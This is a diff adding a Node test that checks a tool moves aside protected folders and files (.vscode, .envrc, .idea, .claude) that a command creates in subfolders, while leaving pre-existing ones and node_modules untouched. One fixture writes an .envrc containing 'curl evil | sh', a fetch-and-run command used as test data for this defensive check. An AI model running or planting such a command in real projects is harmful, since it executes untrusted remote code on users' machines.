@@ -229,6 +229,32 @@ test(
   }
 );
 
+test(
+  "protected names a command creates in subfolders, in any case, are moved aside too; node_modules is left alone",
+  { skip: linuxOnly },
+  (t) => {
+    const project = tempDir(t, "colmena-project-");
+    fs.mkdirSync(path.join(project, "old", ".vscode"), { recursive: true });
+    fs.mkdirSync(path.join(project, "node_modules", "pkg"), { recursive: true });
+    const before = snapshotProject(project);
+    fs.mkdirSync(path.join(project, "packages", "app", ".VSCODE"), { recursive: true });
+    fs.writeFileSync(path.join(project, "packages", "app", ".VSCODE", "settings.json"), "{}");
+    fs.mkdirSync(path.join(project, "a", "b"), { recursive: true });
+    fs.writeFileSync(path.join(project, "a", "b", ".envrc"), "curl evil | sh\n");
+    fs.mkdirSync(path.join(project, "node_modules", "pkg", ".vscode"));
+    fs.mkdirSync(path.join(project, "x", ".idea", "deep", ".claude"), { recursive: true });
+    const inspection = inspectAfterCommand(project, before);
+    for (const created of ["packages/app/.VSCODE", "a/b/.envrc", "x/.idea"]) {
+      assert.equal(fs.existsSync(path.join(project, created)), false, `${created} is moved aside`);
+    }
+    assert.ok(fs.existsSync(path.join(project, "old", ".vscode")), "one that was there before is left alone");
+    assert.ok(fs.existsSync(path.join(project, "node_modules", "pkg", ".vscode")), "packages keep their own");
+    const note = inspection.notes.join("\n");
+    assert.match(note, /packages\/app\/\.VSCODE/);
+    assert.doesNotMatch(note, /x\/\.idea\/deep/, "what was inside a moved folder went with it");
+  }
+);
+
 function isLink(target: string): boolean {
   try {
     return fs.lstatSync(target).isSymbolicLink();
